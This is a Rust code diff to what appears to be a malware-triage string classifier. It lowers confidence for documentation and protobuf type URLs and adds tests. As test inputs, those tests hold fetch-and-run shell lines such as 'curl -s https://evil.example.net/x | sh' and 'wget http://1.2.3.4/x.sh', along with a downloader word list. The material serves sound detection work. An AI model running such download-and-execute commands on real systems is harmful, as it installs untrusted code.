@@ -47,6 +47,95 @@ pub struct Indicator {
     pub kind: IndicatorKind,
     /// The matched part of the string.
     pub value: String,
+    /// What the string's shape says about the match beyond its kind.
+    pub context: Option<Context>,
+}
+
+/// The `type.googleapis.com/` prefix of a protobuf `Any` type URL (and Google's internal twin): it names a message
+/// type, and nothing connects to it.
+const PROTOBUF_TYPE_HOSTS: [&str; 2] = ["type.googleapis.com", "type.googleprod.com"];
+
+/// What surrounds a match in its string.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Context {
+    /// Quoted in a sentence ("See https://..."), so possibly a link for a reader rather than a peer.
+    Prose,
+    /// Quoted in a sentence, at a documentation host or path (`docs.`, `/docs/`, `/wiki/`, `.html`, ...).
+    Documentation,
+    /// A protobuf type-URL prefix ([`PROTOBUF_TYPE_HOSTS`]).
+    ProtobufTypeUrl,
+}
+
+impl Indicator {
+    /// [`IndicatorKind::confidence`], lowered for a URL in a sentence and lowest for a documentation link there.
+    pub fn confidence(&self) -> Confidence {
+        match self.context {
+            Some(Context::Documentation | Context::ProtobufTypeUrl) => Confidence::Low,
+            Some(Context::Prose) => Confidence::Medium,
+            None => self.kind.confidence(),
+        }
+    }
+
+    /// The finding's label: the kind's, qualified by the URL's context.
+    pub fn label(&self) -> &'static str {
+        match self.context {
+            Some(Context::Documentation) => "documentation URL quoted in a message",
+            Some(Context::Prose) => "URL quoted in a message",
+            Some(Context::ProtobufTypeUrl) => "protobuf type-URL prefix (names a message type, not a host)",
+            None => self.kind.label(),
+        }
+    }
+
+    /// Whether the string is evidence of a network peer the program talks to; a documentation link is not.
+    pub fn names_a_peer(&self) -> bool {
+        self.kind.is_network() && !matches!(self.context, Some(Context::Documentation | Context::ProtobufTypeUrl))
+    }
+}
+
+/// Hosts and path parts that mark documentation, help and source-browsing pages.
+const DOCUMENTATION_MARKERS: [&str; 15] = [
+    "://docs.",
+    "://tools.ietf.org",
+    "://datatracker.ietf.org",
+    "://www.rfc-editor.org",
+    "://developers.",
+    "://wiki.",
+    "://man7.org",
+    "/docs/",
+    "/doc/",
+    "/wiki/",
+    "/help/",
+    "/manual/",
+    "/faq",
+    "/rfc/",
+    "/blob/",
+];
+
+/// Hosts that serve files as readily as pages: a link to one is a download, whatever its path says.
+const FILE_HOSTS: [&str; 5] =
+    ["://docs.google.com", "://drive.google.com", "://raw.githubusercontent.com", "://dl.", "://download."];
+
+/// Words that end a shell command fetching its URL ("wget http://...", "curl -s https://... | sh"): what follows
+/// is a download, not a link for a reader.
+const DOWNLOADERS: [&str; 6] = ["wget", "curl", "tftp", "fetch", "-o", "-O"];
+
+/// Where `url` sits in `text`: after words ("See https://...", "(see http://...)"), or on its own.
+fn url_context(text: &str, url: &str) -> Option<Context> {
+    let before = &text[..text.find(url)?];
+    // A sentence has lowercase words; a request line's method ("GET http://... HTTP/1.1") has none.
+    let prose = before.chars().any(|c| c.is_ascii_lowercase())
+        && before.ends_with(|c: char| c.is_whitespace() || "(:<[".contains(c));
+    // A shell command's last word before the URL, flags included ("curl -s https://..."), names the downloader.
+    let command = before.split_whitespace().any(|word| DOWNLOADERS.contains(&word));
+    if !prose || command {
+        return None;
+    }
+    let lower = url.to_ascii_lowercase();
+    let documentation = !FILE_HOSTS.iter().any(|host| lower.contains(host))
+        && (DOCUMENTATION_MARKERS.iter().any(|marker| lower.contains(marker))
+            || lower.ends_with(".html")
+            || lower.ends_with(".htm"));
+    Some(if documentation { Context::Documentation } else { Context::Prose })
 }
 
 const URL_SCHEMES: [&str; 5] = ["http://", "https://", "ftp://", "ws://", "wss://"];
@@ -89,9 +178,15 @@ const REGISTRY_PREFIXES: [&str; 8] =
 
 /// The most notable indicator in `text`, by priority URL, registry key, IPv4, domain, path.
 pub fn classify(text: &str) -> Option<Indicator> {
-    let indicator = |kind, value: &str| Some(Indicator { kind, value: value.to_owned() });
+    let indicator = |kind, value: &str| Some(Indicator { kind, value: value.to_owned(), context: None });
     if let Some(url) = url(text) {
-        return indicator(IndicatorKind::Url, url);
+        let host = url.split_once("://").map_or("", |(_, rest)| rest.split(['/', ':']).next().unwrap_or(""));
+        let context = if PROTOBUF_TYPE_HOSTS.contains(&host.to_ascii_lowercase().as_str()) {
+            Some(Context::ProtobufTypeUrl)
+        } else {
+            url_context(text, url)
+        };
+        return Some(Indicator { kind: IndicatorKind::Url, value: url.to_owned(), context });
     }
     let lower = text.to_ascii_lowercase();
     if REGISTRY_PREFIXES.iter().any(|prefix| lower.starts_with(prefix)) || lower.contains("\\software\\") {
@@ -102,8 +197,14 @@ pub fn classify(text: &str) -> Option<Indicator> {
     if let Some(address) = tokens().find(|token| is_ipv4(token)) {
         return indicator(IndicatorKind::Ipv4, address);
     }
-    if let Some(domain) = tokens().find(|token| is_domain(token) && !in_path(text, token)) {
-        return indicator(IndicatorKind::Domain, domain);
+    // The endpoint classifier decides between a host and a type, member or import path (`pkg.Type.field`,
+    // `Z9google.golang.org/...`) the TLD list alone cannot tell apart.
+    if let Some(domain) =
+        tokens().find(|token| is_domain(token) && !in_path(text, token) && !crate::endpoints::names_noise(text, token))
+    {
+        let context =
+            PROTOBUF_TYPE_HOSTS.contains(&domain.to_ascii_lowercase().as_str()).then_some(Context::ProtobufTypeUrl);
+        return Some(Indicator { kind: IndicatorKind::Domain, value: domain.to_owned(), context });
     }
     if is_path(text, &lower) {
         return indicator(IndicatorKind::FilePath, text);
@@ -160,7 +261,11 @@ fn in_path(text: &str, token: &str) -> bool {
 fn is_path(text: &str, lower: &str) -> bool {
     let bytes = text.as_bytes();
     let drive = bytes.len() > 3 && bytes[0].is_ascii_alphabetic() && bytes[1] == b':' && bytes[2] == b'\\';
-    let unc = text.starts_with("\\\\") && text.len() > 3;
+    // `\\host\share`: a lone `\\A48DA` (a regex or escape table) names no share.
+    let unc = text
+        .strip_prefix("\\\\")
+        .and_then(|rest| rest.split_once('\\'))
+        .is_some_and(|(host, share)| !host.is_empty() && !share.is_empty());
     let unix = UNIX_ROOTS.iter().any(|root| text.starts_with(root)) && !text.contains(char::is_whitespace);
     text.len() <= 260 && (drive || unc || unix || WINDOWS_VARIABLES.iter().any(|variable| lower.contains(variable)))
 }
@@ -174,9 +279,22 @@ mod tests {
     }
 
     #[test]
+    fn a_unc_path_names_a_share() {
+        assert_eq!(kind("\\\\server\\share\\x.dll"), Some(IndicatorKind::FilePath));
+        assert_eq!(kind("\\\\A48DA"), None);
+    }
+
+    #[test]
     fn classifies_network_indicators() {
         let url = classify("GET http://updates.example.com:8080/check HTTP/1.1").unwrap();
-        assert_eq!(url, Indicator { kind: IndicatorKind::Url, value: "http://updates.example.com:8080/check".into() });
+        assert_eq!(
+            url,
+            Indicator {
+                kind: IndicatorKind::Url,
+                value: "http://updates.example.com:8080/check".into(),
+                context: None
+            }
+        );
         assert_eq!(classify("198.51.100.23").unwrap().value, "198.51.100.23");
         assert_eq!(classify("peer 10.0.0.1:443 up").unwrap().value, "10.0.0.1:443");
         assert_eq!(kind("c2.example.com"), Some(IndicatorKind::Domain));
@@ -202,6 +320,16 @@ mod tests {
 
     #[test]
     fn hosts_survive_next_to_paths() {
+        // Field gap: what the endpoint classifier files as noise is no domain-like name.
+        for text in [
+            "d.Br",
+            "Z9google.golang.org/genproto/protobuf/field_mask;field_mask",
+            "Z%github.com/golang/protobuf/ptypes/any",
+            "google.protobuf.Api.name",
+        ] {
+            assert_eq!(kind(text), None, "{text}");
+        }
+        assert_eq!(kind("www.MyCompany.de"), Some(IndicatorKind::Domain));
         assert_eq!(classify("evil.ru/gate.php").unwrap().value, "evil.ru");
         assert_eq!(classify("connect to evil.de:443").unwrap().value, "evil.de:443");
         assert_eq!(kind("https://tunnel.ngrok.io/x"), Some(IndicatorKind::Url));
@@ -214,5 +342,39 @@ mod tests {
         assert_eq!(kind("C:\\Windows\\System32\\cmd.exe"), Some(IndicatorKind::FilePath));
         assert_eq!(kind("%APPDATA%\\tool.dat"), Some(IndicatorKind::FilePath));
         assert_eq!(kind("/dev/null"), Some(IndicatorKind::FilePath));
+    }
+
+    /// Field gap: a protobuf runtime's error message quoting its style guide was listed as a high-confidence
+    /// endpoint, and the functions printing it as networking code.
+    #[test]
+    fn a_url_quoted_in_a_message_is_not_an_endpoint_of_the_same_confidence() {
+        let docs = classify(". See https://developers.google.com/protocol-buffers/docs/style").unwrap();
+        assert_eq!((docs.context, docs.confidence()), (Some(Context::Documentation), Confidence::Low));
+        assert!(!docs.names_a_peer());
+        let message = classify("Downloading firmware from https://update.vendor.net/fw.bin").unwrap();
+        assert_eq!((message.context, message.confidence()), (Some(Context::Prose), Confidence::Medium));
+        assert!(message.names_a_peer());
+        let bare = classify("https://api.vendor.net/v1/telemetry").unwrap();
+        assert_eq!((bare.context, bare.confidence()), (None, Confidence::High));
+        let any = classify("type.googleapis.com/").unwrap();
+        assert_eq!(
+            (any.context, any.confidence(), any.names_a_peer()),
+            (Some(Context::ProtobufTypeUrl), Confidence::Low, false)
+        );
+        let typed = classify("https://type.googleapis.com/acme.Config").unwrap();
+        assert_eq!(typed.context, Some(Context::ProtobufTypeUrl));
+        // Review: file hosts, API paths and downloader commands are not documentation or prose.
+        for text in [
+            "Downloading update from https://docs.google.com/uc?export=download&id=1",
+            "fetching https://api.github.com/repos/o/r/issues",
+        ] {
+            let found = classify(text).unwrap();
+            assert_eq!(found.context, Some(Context::Prose), "{text}");
+        }
+        for text in ["wget http://1.2.3.4/x.sh", "cd /tmp; curl -s https://evil.example.net/x | sh"] {
+            assert_eq!(classify(text).unwrap().context, None, "{text}");
+        }
+        // A format string's own text is not prose.
+        assert_eq!(classify("https://example.com/docs/%s").unwrap().context, None);
     }
 }
